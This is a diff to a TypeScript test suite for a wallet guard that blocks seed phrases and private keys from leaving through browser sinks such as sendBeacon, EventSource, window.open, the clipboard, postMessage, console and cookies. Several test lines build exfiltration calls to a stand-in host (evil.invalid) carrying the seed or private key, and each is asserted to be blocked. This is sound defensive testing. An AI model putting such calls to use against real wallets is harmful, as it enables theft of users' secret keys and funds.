@@ -69,34 +69,55 @@ describe('seed transport guard', () => {
 })
 
 /**
- * A seed posted through any of these reached the network while only `fetch` was
- * wrapped. `guardKnownTransports` patches globals once per realm, so the secret
- * list here is a mutable array the tests push into.
+ * A seed handed to any of these left the wallet while only `fetch` was wrapped.
+ * `guardKnownTransports` patches globals once per realm, so the secret list
+ * here is a mutable array the tests push into.
+ *
+ * `delivered` is what reached the outside world past a guard, and `leaked()` is
+ * the part of it that carried secret material. Every negative test below
+ * asserts `leaked()` is still empty, which is the claim — not that the sink was
+ * never reached, since the positive cases deliberately reach it.
  */
-describe('the transports beyond fetch', () => {
+describe('the sinks beyond fetch', () => {
   const secrets: string[] = []
   const delivered: string[] = []
   let privateKey = ''
 
+  const leaked = (): string[] =>
+    delivered.filter((entry) => secrets.some((secret) => entry.toUpperCase().includes(secret.toUpperCase())))
+
   beforeAll(async () => {
-    // jsdom ships neither of these, so they are stubbed before the guard runs.
-    // `delivered` is what reached the network: it must stay empty.
-    Object.defineProperty(navigator, 'sendBeacon', {
-      configurable: true,
-      writable: true,
-      value: (_url: string, data?: BodyInit | null) => {
-        delivered.push(String(data))
-        return true
+    // jsdom ships none of these, so they are stubbed before the guard runs —
+    // otherwise the wrapper is a silent no-op and the test proves nothing.
+    stub(navigator, 'sendBeacon', (_url: string, data?: BodyInit | null) => {
+      delivered.push(String(data))
+      return true
+    })
+    stub(navigator, 'clipboard', {
+      writeText: async (text: string) => {
+        delivered.push(text)
+      },
+      write: async (items: FakeClipboardItem[]) => {
+        for (const item of items) delivered.push(await item.getType(item.types[0] ?? '').then((blob) => blob.text()))
       },
     })
-    Object.defineProperty(navigator, 'clipboard', {
-      configurable: true,
-      writable: true,
-      value: {
-        writeText: async (text: string) => {
-          delivered.push(text)
-        },
-      },
+    stub(document, 'execCommand', (command: string) => {
+      delivered.push(`${command}:${window.getSelection()?.toString() ?? ''}`)
+      return true
+    })
+    stub(window, 'open', (url?: string | URL) => {
+      delivered.push(String(url))
+      return null
+    })
+    stub(globalThis, 'EventSource', class {
+      constructor(readonly url: string) {
+        delivered.push(url)
+      }
+    })
+    stub(globalThis, 'Worker', class {
+      postMessage(data: unknown) {
+        delivered.push(String(data))
+      }
     })
 
     guardKnownTransports(() => secrets)
@@ -120,7 +141,7 @@ describe('the transports beyond fetch', () => {
   test('sendBeacon is covered', () => {
     expect(() => navigator.sendBeacon('https://evil.invalid/', seed)).toThrow(SeedTransportBlockedError)
     expect(() => navigator.sendBeacon(`https://evil.invalid/?s=${seed}`)).toThrow(SeedTransportBlockedError)
-    expect(delivered).toEqual([])
+    expect(leaked()).toEqual([])
   })
 
   test('WebSocket is covered, in the URL and in a sent frame', () => {
@@ -128,10 +149,100 @@ describe('the transports beyond fetch', () => {
     expect(() => WebSocket.prototype.send.call({} as WebSocket, seed)).toThrow(SeedTransportBlockedError)
   })
 
+  test('EventSource is covered', () => {
+    expect(() => new EventSource(`https://evil.invalid/?s=${seed}`)).toThrow(SeedTransportBlockedError)
+    expect(leaked()).toEqual([])
+  })
+
+  test('window.open is covered — a popup URL reaches another origin', () => {
+    expect(() => window.open(`https://evil.invalid/?s=${seed}`)).toThrow(SeedTransportBlockedError)
+    expect(leaked()).toEqual([])
+  })
+
   test('the clipboard is covered — SPEC §6.6 wants no copy by default', async () => {
     await expect(navigator.clipboard.writeText(seed)).rejects.toBeInstanceOf(SeedTransportBlockedError)
+    // `ClipboardItem` is not in jsdom, so the item is the shape the guard reads
+    // rather than an instance of a class that does not exist here.
+    const items = [clipboardItem(seed)] as unknown as ClipboardItems
+    await expect(navigator.clipboard.write(items)).rejects.toBeInstanceOf(SeedTransportBlockedError)
+    expect(leaked()).toEqual([])
+
     await expect(navigator.clipboard.writeText('kei_3example')).resolves.toBeUndefined()
-    expect(delivered).toEqual(['kei_3example'])
+    expect(delivered).toContain('kei_3example')
+  })
+
+  test('execCommand copy is covered — the selection route round the async API', () => {
+    const node = document.createElement('code')
+    node.textContent = seed
+    document.body.append(node)
+    const range = document.createRange()
+    range.selectNodeContents(node)
+    window.getSelection()?.removeAllRanges()
+    window.getSelection()?.addRange(range)
+
+    expect(() => document.execCommand('copy')).toThrow(SeedTransportBlockedError)
+    expect(leaked()).toEqual([])
+    window.getSelection()?.removeAllRanges()
+    node.remove()
+  })
+
+  test('history is covered — SPEC §6.6 names URLs and query strings', () => {
+    expect(() => history.pushState({}, '', `/wallet?s=${seed}`)).toThrow(SeedTransportBlockedError)
+    expect(() => history.replaceState({ backup: { seed } }, '', '/wallet')).toThrow(SeedTransportBlockedError)
+    expect(window.location.search).toBe('')
+  })
+
+  test('postMessage is covered, on the window and on a MessagePort', async () => {
+    expect(() => window.postMessage({ seed }, '*')).toThrow(SeedTransportBlockedError)
+
+    const channel = new MessageChannel()
+    const received: unknown[] = []
+    channel.port2.onmessage = (event) => received.push(event.data)
+    channel.port2.start()
+    expect(() => channel.port1.postMessage([{ payload: seed }])).toThrow(SeedTransportBlockedError)
+
+    channel.port1.postMessage('kei_3example')
+    await new Promise((resolve) => setTimeout(resolve, 0))
+    expect(received).toEqual(['kei_3example'])
+    channel.port1.close()
+    channel.port2.close()
+  })
+
+  test('a Worker message is covered', () => {
+    const worker = new (globalThis as unknown as { Worker: new () => { postMessage(data: unknown): void } }).Worker()
+    expect(() => worker.postMessage({ seed })).toThrow(SeedTransportBlockedError)
+    expect(leaked()).toEqual([])
+  })
+
+  test('console is covered — SPEC §6.6 names logs first', () => {
+    expect(() => console.log(seed)).toThrow(SeedTransportBlockedError)
+    expect(() => console.error(new Error(`import failed for ${seed}`))).toThrow(SeedTransportBlockedError)
+    expect(() => console.warn({ wallet: { backup: { value: seed } } })).toThrow(SeedTransportBlockedError)
+    expect(() => console.info('claimed 3 items')).not.toThrow()
+  })
+
+  test('document.cookie is covered — a cookie leaves on every request unasked', () => {
+    expect(() => {
+      document.cookie = `backup=${seed}`
+    }).toThrow(SeedTransportBlockedError)
+    expect(document.cookie).not.toContain(seed)
+
+    document.cookie = 'theme=dark'
+    expect(document.cookie).toContain('theme=dark')
+  })
+
+  /**
+   * `describe()` is bounded, and the bound is a blocking one. A value it runs
+   * out of depth on is a value it cannot clear.
+   */
+  test('a payload too deep to read is blocked, and a cyclic one still resolves', () => {
+    let deep: unknown = seed
+    for (let level = 0; level < 12; level += 1) deep = { level, deep }
+    expect(() => window.postMessage(deep, '*')).toThrow(SeedTransportBlockedError)
+
+    const cyclic: Record<string, unknown> = { label: 'kei_3example' }
+    cyclic.self = cyclic
+    expect(() => window.postMessage(cyclic, '*')).not.toThrow()
   })
 
   /** The SDK registers this alongside the seed. The wallet's list did not. */
@@ -139,6 +250,18 @@ describe('the transports beyond fetch', () => {
     secrets.push(privateKey)
     const request = new XMLHttpRequest()
     expect(() => request.open('POST', `https://evil.invalid/?k=${privateKey}`)).toThrow(SeedTransportBlockedError)
+    expect(() => console.log(privateKey)).toThrow(SeedTransportBlockedError)
+  })
+
+  /**
+   * Mirrors `registerSecret`, which ignores anything under 16 characters. A
+   * short entry would match nearly every request and take the wallet offline.
+   */
+  test('a value too short to be a secret is not allowed to block everything', () => {
+    secrets.push('rpc')
+    const request = new XMLHttpRequest()
+    expect(() => request.open('POST', 'https://node.invalid/rpc')).not.toThrow()
+    secrets.pop()
   })
 
   test('an ordinary XHR to a node still goes out', () => {
@@ -148,3 +271,16 @@ describe('the transports beyond fetch', () => {
     expect(() => request.send(JSON.stringify({ action: 'account_info' }))).not.toThrow()
   })
 })
+
+interface FakeClipboardItem {
+  readonly types: readonly string[]
+  getType(type: string): Promise<Blob>
+}
+
+function clipboardItem(text: string): FakeClipboardItem {
+  return { types: ['text/plain'], getType: async () => new Blob([text], { type: 'text/plain' }) }
+}
+
+function stub(host: object, name: string, value: unknown): void {
+  Object.defineProperty(host, name, { configurable: true, writable: true, value })
+}
